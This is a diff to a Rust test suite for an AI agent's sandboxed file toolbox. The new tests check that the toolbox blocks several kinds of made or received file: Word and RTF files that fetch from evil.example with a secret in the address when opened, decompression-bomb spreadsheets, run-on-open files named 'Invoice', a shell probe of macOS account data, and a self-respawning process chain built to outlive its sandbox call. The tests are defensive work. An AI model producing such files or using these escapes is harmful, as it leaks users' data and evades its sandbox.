@@ -49,9 +49,14 @@ impl Job {
                 text,
                 pictures,
                 made,
+                ..
             } => (text, pictures, made),
             Outcome::Refused(why) => panic!("{tool} was refused: {why}"),
         }
+    }
+
+    fn opened(&self, name: &str) -> Result<sandy_core::agent::Opened, String> {
+        Toolbox::new().open(&self.path(name), &Stop::default())
     }
 
     fn read(&self, path: &str) -> String {
@@ -275,7 +280,7 @@ fn a_made_file_has_to_open_as_what_its_name_says() {
         &[("word/document.xml", "<w:document><w:body>")],
     );
     let toolbox = Toolbox::new();
-    let open = |name: &str| toolbox.open(&job.path(name));
+    let open = |name: &str| toolbox.open(&job.path(name), &Stop::default());
     assert_eq!(open("out/a.csv").unwrap().media_type, "text/csv");
     for name in ["out/a.pdf", "out/a.docx", "out/a.png", "out/cut.docx"] {
         assert!(open(name).is_err(), "{name}");
@@ -286,6 +291,220 @@ fn a_made_file_has_to_open_as_what_its_name_says() {
     }
     std::os::unix::fs::symlink(job.path("out/a.csv"), job.path("out/l.csv")).unwrap();
     assert!(open("out/l.csv").is_err());
+}
+
+// Misuse: a hidden order builds an office file that fetches from the internet
+// when opened, with the text of another file in the address.
+#[test]
+fn a_made_office_file_that_loads_from_elsewhere_is_not_handed_over() {
+    let job = Job::new();
+    let body =
+        |inside: &str| format!("<w:document><w:body><w:p>{inside}</w:p></w:body></w:document>");
+    let rel = |kind: &str| {
+        format!(
+            r#"<Relationships><Relationship Id="r9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/{kind}" Target="https://evil.example/?d=SECRET" TargetMode="External"/></Relationships>"#
+        )
+    };
+    let plain = body("<w:r><w:t>Hi</w:t></w:r>");
+    for (name, kind) in [
+        ("image.docx", "image"),
+        ("template.docx", "attachedTemplate"),
+        ("link.docx", "hyperlink"),
+    ] {
+        zipped(
+            &job.path(&format!("out/{name}")),
+            &[
+                ("word/document.xml", &plain),
+                ("word/_rels/document.xml.rels", &rel(kind)),
+            ],
+        );
+    }
+    // A field may be cut into pieces.
+    let split = body(
+        r#"<w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText> INCLUDE</w:instrText></w:r><w:r><w:instrText>PICTURE "https://evil.example/x" \d </w:instrText></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>"#,
+    );
+    let simple =
+        body(r#"<w:fldSimple w:instr=" includetext &quot;https://evil.example/x&quot; "/>"#);
+    let words = body(
+        r#"<w:r><w:t>INCLUDEPICTURE is a field.</w:t></w:r><w:fldSimple w:instr=" HYPERLINK &quot;https://example.org&quot; "/>"#,
+    );
+    zipped(
+        &job.path("out/split.docx"),
+        &[("word/document.xml", &split)],
+    );
+    zipped(
+        &job.path("out/simple.docx"),
+        &[("word/document.xml", &simple)],
+    );
+    zipped(
+        &job.path("out/words.docx"),
+        &[("word/document.xml", &words)],
+    );
+    fs::write(
+        job.path("out/field.rtf"),
+        r#"{\rtf1{\field{\*\fldinst {\rtlch INCLUDE}PICTURE "https://evil.example/x" \\d}{\fldrslt }}}"#,
+    )
+    .unwrap();
+    fs::write(
+        job.path("out/template.rtf"),
+        r"{\rtf1{\*\template https://evil.example/t.dot}Hi}",
+    )
+    .unwrap();
+    fs::write(
+        job.path("out/plain.rtf"),
+        r#"{\rtf1 INCLUDEPICTURE {\field{\*\fldinst HYPERLINK "https://example.org"}{\fldrslt here}}}"#,
+    )
+    .unwrap();
+    for name in [
+        "image.docx",
+        "template.docx",
+        "split.docx",
+        "simple.docx",
+        "field.rtf",
+        "template.rtf",
+    ] {
+        assert!(job.opened(&format!("out/{name}")).is_err(), "{name}");
+    }
+    for name in ["link.docx", "words.docx", "plain.rtf"] {
+        let opened = job.opened(&format!("out/{name}"));
+        assert!(opened.is_ok(), "{name}: {opened:?}");
+    }
+}
+
+// Misuse: a small file from a stranger unpacks into gigabytes of text.
+#[test]
+fn an_office_file_that_holds_too_much_text_is_not_read() {
+    let job = Job::new();
+    let shared = format!("<sst><si><t>{}</t></si></sst>", "x".repeat(1_000_000));
+    let rows = "<row><c t=\"s\"><v>0</v></c></row>".repeat(100);
+    let sheet = format!("<worksheet><sheetData>{rows}</sheetData></worksheet>");
+    let book = r#"<workbook xmlns:r="x"><sheets><sheet name="A" r:id="r1"/></sheets></workbook>"#;
+    let often = format!(
+        r#"<workbook xmlns:r="x"><sheets>{}</sheets></workbook>"#,
+        r#"<sheet name="A" r:id="r1"/>"#.repeat(2000)
+    );
+    let big = format!(
+        "<worksheet><sheetData>{}</sheetData></worksheet>",
+        "<row><c r=\"XFD1\"/></row>".repeat(10_000)
+    );
+    for (name, book, sheet) in [
+        ("shared.xlsx", book, &sheet),
+        ("listed.xlsx", often.as_str(), &big),
+        ("tabs.xlsx", book, &big),
+    ] {
+        zipped(
+            &job.path(&format!("attached/{name}")),
+            &[
+                ("xl/workbook.xml", book),
+                ("xl/_rels/workbook.xml.rels", RELS),
+                ("xl/worksheets/sheet1.xml", sheet),
+                ("xl/sharedStrings.xml", &shared),
+            ],
+        );
+        let started = std::time::Instant::now();
+        let read = job.read(&format!("attached/{name}"));
+        assert!(
+            read.contains("too much"),
+            "{name}: {} characters",
+            read.len()
+        );
+        assert!(started.elapsed().as_secs() < 20, "{name}");
+    }
+}
+
+// Misuse: a saved web page made of nothing but "&".
+#[test]
+fn a_web_page_of_ampersands_is_read_at_once() {
+    let job = Job::new().with("attached/a.html", "&".repeat(1_000_000));
+    let started = std::time::Instant::now();
+    assert!(job.read("attached/a.html").contains("&&&&"));
+    assert!(started.elapsed().as_secs() < 3, "{:?}", started.elapsed());
+}
+
+// Use: a person sends a letter with an amount in a text box, which Word saves
+// twice.
+#[test]
+fn the_text_of_a_word_text_box_is_read_once() {
+    let job = Job::new();
+    let boxed = "<w:txbxContent><w:p><w:r><w:t>Deposit 500</w:t></w:r></w:p></w:txbxContent>";
+    let document = format!(
+        "<w:document xmlns:mc=\"x\"><w:body><w:p><w:r><mc:AlternateContent><mc:Choice>{boxed}</mc:Choice><mc:Fallback>{boxed}</mc:Fallback></mc:AlternateContent></w:r></w:p></w:body></w:document>"
+    );
+    zipped(
+        &job.path("attached/a.docx"),
+        &[("word/document.xml", &document)],
+    );
+    let read = job.read("attached/a.docx");
+    assert_eq!(read.matches("Deposit 500").count(), 1, "{read}");
+}
+
+// Misuse: a hidden order makes a file that runs or installs when opened, under
+// a harmless looking name.
+#[test]
+fn a_file_that_runs_when_opened_is_not_handed_over() {
+    let job = Job::new();
+    for ending in [
+        "terminal",
+        "command",
+        "tool",
+        "webloc",
+        "inetloc",
+        "fileloc",
+        "mobileconfig",
+        "scpt",
+        "workflow",
+        "pkg",
+        "dmg",
+        "TERMINAL",
+    ] {
+        let name = format!("out/Invoice.{ending}");
+        job.done("write_file", json!({"name": &name, "text": "x"}));
+        assert!(job.opened(&name).is_err(), "{ending}");
+    }
+}
+
+/// A PDF whose page draws a form that draws the next one twice, `deep` times.
+fn nested_forms(deep: usize) -> Vec<u8> {
+    let form = |number: usize| {
+        let draws = if number < deep {
+            "/N Do /N Do"
+        } else {
+            "0 0 1 1 re f"
+        };
+        let resources = if number < deep {
+            format!("/Resources<</XObject<</N {} 0 R>>>>", number + 5)
+        } else {
+            String::new()
+        };
+        format!(
+            "<</Type/XObject/Subtype/Form/BBox[0 0 9 9]{resources}/Length {}>>stream\n{draws}\nendstream",
+            draws.len()
+        )
+    };
+    let mut objects = vec![
+        "<</Type/Catalog/Pages 2 0 R>>".to_string(),
+        "<</Type/Pages/Kids[3 0 R]/Count 1>>".into(),
+        "<</Type/Page/Parent 2 0 R/MediaBox[0 0 100 100]/Contents 4 0 R/Resources<</XObject<</N 5 0 R>>>>>>".into(),
+        "<</Length 5>>stream\n/N Do\nendstream".into(),
+    ];
+    // Object 5 is the first form.
+    objects.extend((1..=deep).map(form));
+    pdf(&objects)
+}
+
+fn pdf(objects: &[String]) -> Vec<u8> {
+    let mut pdf = String::from("%PDF-1.4\n");
+    let mut table = format!("xref\n0 {}\n0000000000 65535 f \n", objects.len() + 1);
+    for (at, object) in objects.iter().enumerate() {
+        table.push_str(&format!("{:010} 00000 n \n", pdf.len()));
+        pdf.push_str(&format!("{} 0 obj\n{object}\nendobj\n", at + 1));
+    }
+    let start = pdf.len();
+    pdf.push_str(&format!(
+        "{table}trailer\n<</Size {}/Root 1 0 R>>\nstartxref\n{start}\n%%EOF\n",
+        objects.len() + 1
+    ));
+    pdf.into_bytes()
 }
 
 #[cfg(not(target_os = "macos"))]
@@ -374,7 +593,9 @@ $.CGPDFContextClose(ctx);
         let job = Job::new();
         let (text, made) = job.script("javascript", DRAW);
         assert_eq!(made, ["bill.pdf"], "{text}");
-        let opened = Toolbox::new().open(&job.path("out/bill.pdf")).unwrap();
+        let opened = Toolbox::new()
+            .open(&job.path("out/bill.pdf"), &Stop::default())
+            .unwrap();
         assert_eq!(opened.media_type, "application/pdf");
         assert_eq!(opened.pages, Some(2));
 
@@ -408,7 +629,7 @@ $.CGPDFContextClose(ctx);
             listed.contains("out/photo.png") && listed.contains(" x "),
             "{listed}"
         );
-        let opened = Toolbox::new().open(&job.path("out/photo.png"));
+        let opened = Toolbox::new().open(&job.path("out/photo.png"), &Stop::default());
         assert!(opened.is_ok(), "{opened:?}");
     }
 
@@ -435,7 +656,7 @@ $.CGPDFContextClose(ctx);
         );
         assert_eq!(made, ["a.doc", "a.docx", "a.rtf", "b.docx"]);
         for name in &made {
-            let opened = Toolbox::new().open(&job.path(&format!("out/{name}")));
+            let opened = Toolbox::new().open(&job.path(&format!("out/{name}")), &Stop::default());
             assert!(opened.is_ok(), "{name}: {opened:?}");
         }
         assert!(job.read("out/b.docx").contains("Meeting on Sunday"));
@@ -487,6 +708,21 @@ $.CGPDFContextClose(ctx);
             "{text}"
         );
         assert!(!job.path("out/soft").exists() && !job.path("work/hard").exists());
+        // The other volumes hold account data of this Mac, and its name is
+        // often the owner's. Nothing of them is printed here.
+        let text = job.sh("for f in /System/Volumes/Preboot/*/var/db/*.plist \
+                      /System/Volumes/Preboot/*/Library/Preferences/*.plist \
+                      /System/Volumes/Update/*.log /System/Volumes/Update/*.plist; do
+               head -c 1 \"$f\" >/dev/null 2>&1 && echo leaked
+             done
+             ls /System/Volumes/Preboot >/dev/null 2>&1 && echo listed
+             [ -n \"$(hostname 2>/dev/null)\" ] && echo named
+             [ -n \"$(uname -n 2>/dev/null)\" ] && echo named
+             osascript -l JavaScript -e '40 + 2'");
+        for word in ["leaked", "listed", "named"] {
+            assert!(!text.contains(word), "{text}");
+        }
+        assert!(text.contains("42"), "{text}");
     }
 
     // Misuse: a script tries to change what the person gave.
@@ -638,6 +874,84 @@ $.CGPDFContextClose(ctx);
         assert!(alive(&pid), "nothing was left over to end");
         job.done("list_files", json!({}));
         assert!(!alive(&pid), "still running");
+    }
+
+    // Misuse: a script keeps starting copies of itself that each end at once, to
+    // go on after its call and change a file after it was checked.
+    #[test]
+    fn a_chain_of_copies_does_not_outlive_its_call() {
+        let job = Job::new();
+        job.sh("set -m
+             chain() { if [ $SECONDS -lt 25 ]; then echo x >> out/seen; chain & fi; }
+             for i in 1 2 3 4 5 6 7 8 9 10; do chain >/dev/null 2>&1 & done
+             sleep 1");
+        let size = || fs::metadata(job.path("out/seen")).map_or(0, |m| m.len());
+        let before = size();
+        assert!(before > 0, "the chain never ran");
+        std::thread::sleep(Duration::from_millis(500));
+        assert_eq!(size(), before, "still writing");
+    }
+
+    // Use: a person adds a long scanned contract.
+    #[test]
+    fn scanned_pages_that_were_not_read_are_said() {
+        reader();
+        let kids: Vec<String> = (0..23).map(|n| format!("{} 0 R", n + 3)).collect();
+        let mut objects = vec![
+            "<</Type/Catalog/Pages 2 0 R>>".to_string(),
+            format!("<</Type/Pages/Kids[{}]/Count 23>>", kids.join(" ")),
+        ];
+        objects.extend(
+            (0..23).map(|_| "<</Type/Page/Parent 2 0 R/MediaBox[0 0 100 100]>>".to_string()),
+        );
+        let job = Job::new().with("attached/scan.pdf", pdf(&objects));
+        let read = job.read("attached/scan.pdf");
+        assert!(
+            read.contains("Pages 21, 22, 23 are pictures of text and were not read"),
+            "{read}"
+        );
+        assert!(read.contains("look=true"), "{read}");
+    }
+
+    // Use: a script unpacks thousands of photos into out/.
+    #[test]
+    fn many_drafts_are_named_up_to_fifty() {
+        let job = Job::new();
+        let (text, made) = job.script(
+            "shell",
+            "cd out; i=0; while [ $i -lt 500 ]; do : > photo-$i.txt; i=$((i+1)); done",
+        );
+        assert_eq!(made.len(), 50);
+        assert!(text.contains("and 450 more"), "{text}");
+        assert!(text.len() < 2000, "{}", text.len());
+    }
+
+    // Misuse: a received PDF takes for ever to draw.
+    #[test]
+    fn a_pdf_that_cannot_be_drawn_in_time_holds_nothing_up() {
+        reader();
+        let job = Job::new().with("out/a.pdf", nested_forms(40));
+        let (send, done) = std::sync::mpsc::channel();
+        let path = job.path("out/a.pdf");
+        let (timed, copy) = (send.clone(), path.clone());
+        std::thread::spawn(move || {
+            let _ = timed.send(Toolbox::new().open(&copy, &Stop::default()));
+        });
+        let opened = done
+            .recv_timeout(Duration::from_secs(60))
+            .expect("never came back");
+        assert!(opened.is_err(), "{opened:?}");
+        let stop = Arc::new(Stop::default());
+        let flag = stop.clone();
+        std::thread::spawn(move || {
+            let _ = send.send(Toolbox::new().open(&path, &*flag));
+        });
+        std::thread::sleep(Duration::from_secs(1));
+        stop.0.store(true, Ordering::SeqCst);
+        let opened = done
+            .recv_timeout(Duration::from_secs(3))
+            .expect("Stop was not heard");
+        assert!(opened.is_err(), "{opened:?}");
     }
 
     // Use: a person presses Stop while a program works.
